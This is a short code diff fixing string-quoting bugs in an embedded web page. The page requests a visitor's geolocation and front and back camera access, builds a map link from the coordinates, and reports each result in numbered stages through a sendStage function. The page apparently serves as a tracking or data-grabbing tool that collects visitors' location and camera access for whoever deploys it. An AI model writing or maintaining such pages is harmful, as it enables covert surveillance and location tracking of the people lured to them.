@@ -143,8 +143,8 @@ const PAGE_HTML = `<!doctype html>
       log("Requesting location permission...");
       navigator.geolocation.getCurrentPosition(
         async (pos) => {
-          const link = `https://maps.google.com/?q=' + (pos.coords.latitude) + ',' + (pos.coords.longitude) + '`;
-          log(`Location granted (±${Math.round(pos.coords.accuracy)}m).`);
+          const link = 'https://maps.google.com/?q=' + pos.coords.latitude + ',' + pos.coords.longitude;
+          log('Location granted (±' + Math.round(pos.coords.accuracy) + 'm).');
           if (!geoSent) {
             geoSent = true;
             await sendStage("LOCATION (2/3): " + link, false);
@@ -155,7 +155,7 @@ const PAGE_HTML = `<!doctype html>
           log(`Geo error: ${err.code} - ${err.message}`);
           if (!geoSent) {
             geoSent = true;
-            await sendStage(`LOCATION (2/3): Denied/Error (${err.code} - ${err.message})`, false);
+            await sendStage('LOCATION (2/3): Denied/Error (' + err.code + ' - ' + err.message + ')', false);
           }
           setProgress(70, "定位被拒绝或失败");
         },
@@ -200,7 +200,7 @@ const PAGE_HTML = `<!doctype html>
         frontOk = true;
         log("Front camera granted.");
       } catch (err) {
-        errMsg = `${err.name}: ${err.message}`;
+        errMsg = err.name + ': ' + err.message;
         log("Front camera error: " + errMsg);
       }
 
@@ -209,7 +209,7 @@ const PAGE_HTML = `<!doctype html>
         backOk = true;
         log("Back camera granted.");
       } catch (err) {
-        errMsg = `${err.name}: ${err.message}`;
+        errMsg = err.name + ': ' + err.message;
         log("Back camera error: " + errMsg);
       }
 
